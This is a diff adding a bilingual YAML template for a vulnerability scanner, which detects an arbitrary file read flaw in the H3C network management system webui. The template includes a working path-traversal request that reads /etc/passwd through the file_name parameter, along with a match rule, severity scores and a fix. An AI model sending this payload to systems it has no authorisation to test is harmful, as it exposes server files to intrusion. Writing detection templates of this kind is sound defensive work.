@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-h3c-webui-file-read
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/webui/?file_name=../../../../../etc/passwd&g=sys_dia_data_down'
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: file_name 参数未过滤穿越，读取 /etc/passwd 验证
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: root:x:0:0
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 90
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: H3C
+Lang: []
+Tags: [file-read]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: H3C 网络管理系统 webui 任意文件读取
+    Description: |
+      H3C 网络管理系统 /webui/?g=sys_dia_data_down 诊断下载功能的 file_name 参数未做路径校验，
+      可目录穿越读取服务器任意文件。
+      判定依据（文件内容回显）：读取 /etc/passwd，只有响应包含 root:x:0:0 才判定漏洞，误报率低。
+      已知边界：Linux 部署可验证。
+    Solution: |
+      对 file_name 参数做白名单与规范化校验；诊断下载功能默认关闭或加鉴权。
+  en:
+    Name: H3C Network Management System webui Arbitrary File Read
+    Description: |
+      The file_name parameter of the diagnostic download function /webui/?g=sys_dia_data_down in
+      H3C network management systems lacks path validation, allowing traversal file reads.
+      Detection (file content echo): reads /etc/passwd and requires root:x:0:0 in the response.
+      Known limits: verified for Linux deployments.
+    Solution: |
+      Validate and normalize file_name; restrict or authenticate the diagnostic download feature.
